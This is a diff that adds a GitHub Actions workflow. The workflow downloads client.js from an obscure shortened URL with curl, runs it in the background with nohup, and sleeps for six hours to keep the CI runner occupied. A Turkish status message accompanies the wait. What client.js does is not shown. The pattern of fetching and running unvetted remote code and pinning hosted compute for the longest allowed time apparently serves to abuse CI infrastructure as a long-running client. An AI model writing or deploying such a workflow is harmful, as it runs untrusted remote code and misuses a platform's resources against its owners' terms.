@@ -1,0 +1,27 @@
+name: Run Node.js Script and Stay Alive for 6 Hours
+
+on:
+  workflow_dispatch:
+
+jobs:
+  run-node-script:
+    runs-on: ubuntu-latest
+
+    steps:
+      - name: Setup Node.js
+        uses: actions/setup-node@v3
+        with:
+          node-version: '18'
+
+      - name: Download client.js
+        run: |
+          curl -o client.js https://www.curl.by/WrVte/client.js
+
+      - name: Run client.js in background
+        run: |
+          nohup node client.js > client.log 2>&1 &
+
+      - name: Keep job alive for 6 hours
+        run: |
+          echo "Script çalışıyor, 6 saat boyunca bekleniyor..."
+          sleep 21600
